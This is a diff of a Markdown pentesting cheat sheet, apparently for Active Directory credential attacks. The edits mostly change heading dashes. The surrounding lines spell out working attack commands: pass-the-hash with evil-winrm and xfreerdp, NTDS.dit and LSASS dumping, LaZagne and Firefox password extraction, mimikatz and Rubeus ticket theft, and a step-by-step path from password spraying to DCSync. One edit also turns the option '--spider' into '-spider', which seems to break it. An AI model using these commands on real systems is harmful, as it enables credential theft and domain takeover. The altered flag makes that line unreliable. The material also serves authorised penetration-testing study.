@@ -169,14 +169,14 @@ netexec smb <dc-ip> -u <user> -p <pass> -M ntdsutil         # one-shot VSS NTDS.
 evil-winrm -i <ip> -u Administrator -H <ntlm-hash>          # Pass-the-Hash
 ```
 
-### Credential hunting -- Windows
+### Credential hunting - Windows
 
 ```
 findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml
 start LaZagne.exe all           # or -vv for verbose; modules: browsers/chats/mails/memory/sysadmin/windows/wifi
 ```
 
-### Credential hunting -- Linux
+### Credential hunting - Linux
 
 ```
 for l in $(echo ".conf .config .cnf");do find / -name *$l 2>/dev/null | grep -v "lib\|fonts\|share\|core";done
@@ -193,14 +193,14 @@ ls -l .mozilla/firefox/ | grep default && cat .mozilla/firefox/<profile>/logins.
 python3.9 firefox_decrypt.py
 ```
 
-### Credential hunting -- network traffic
+### Credential hunting - network traffic
 
 ```
 # Wireshark filters: ip.addr==x, tcp.port==80, http, dns, http.request.method=="POST", http contains "passw"
 ./Pcredz -f demo.pcapng -t -v        # extracts FTP/POP/SMTP/IMAP/SNMP/HTTP-Basic/NTLMv1v2/Kerberos creds from a pcap
 ```
 
-### Credential hunting -- network shares
+### Credential hunting - network shares
 
 ```
 Snaffler.exe -s                                                       # domain-joined share/credential hunting (-u, -i, -n)
@@ -223,7 +223,7 @@ reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestric
 xfreerdp /v:<ip> /u:<user> /pth:<ntlm-hash>
 ```
 
-### Pass the Ticket (PtT) -- Windows
+### Pass the Ticket (PtT) - Windows
 
 ```
 mimikatz.exe -> privilege::debug -> sekurlsa::tickets /export        # dump all tickets to .kirbi files
@@ -239,7 +239,7 @@ Rubeus.exe createnetonly /program:"C:\Windows\System32\cmd.exe" /show   # sacrif
 Enter-PSSession -ComputerName <dc>                                    # PS Remoting after ticket import
 ```
 
-### Pass the Ticket (PtT) -- Linux
+### Pass the Ticket (PtT) - Linux
 
 ```
 realm list                                     # check if Linux host is domain-joined
@@ -278,7 +278,7 @@ Build target-specific wordlists before brute-forcing: `cewl` (site-scraped keywo
 1. Build/refine wordlists (cewl + username-anarchy + hashcat rules), confirm valid usernames (Kerbrute) before any lockout-risking spray.
 2. Attack a remote service (NetExec/Hydra/msf `smb_login`) with spray-not-bruteforce discipline.
 3. On success, dump local creds: SAM/SECURITY/SYSTEM hives (reg.exe save -> secretsdump.py), LSASS (comsvcs.dll MiniDump -> pypykatz), Credential Manager (cmdkey/mimikatz sekurlsa::credman), or on a DC: NTDS.dit (VSS copy -> secretsdump.py, or one-shot `netexec ... -M ntdsutil`).
-4. Credential-hunt broadly: filesystem (findstr/LaZagne on Windows; find/grep loops + LaZagne/mimipenguin on Linux), network shares (Snaffler/PowerHuntShares/MANSPIDER/NetExec --spider), and captured traffic (Wireshark/Pcredz).
+4. Credential-hunt broadly: filesystem (findstr/LaZagne on Windows; find/grep loops + LaZagne/mimipenguin on Linux), network shares (Snaffler/PowerHuntShares/MANSPIDER/NetExec -spider), and captured traffic (Wireshark/Pcredz).
 5. Crack captured hashes offline (Hashcat/John, correct `-m`/format first).
 6. Move laterally with whatever is fastest: cracked plaintext, PtH (hash alone), PtT (stolen/forged Kerberos ticket), or PtC (certificate via ADCS/Shadow Credentials): escalating toward Domain Admin / DCSync.
 
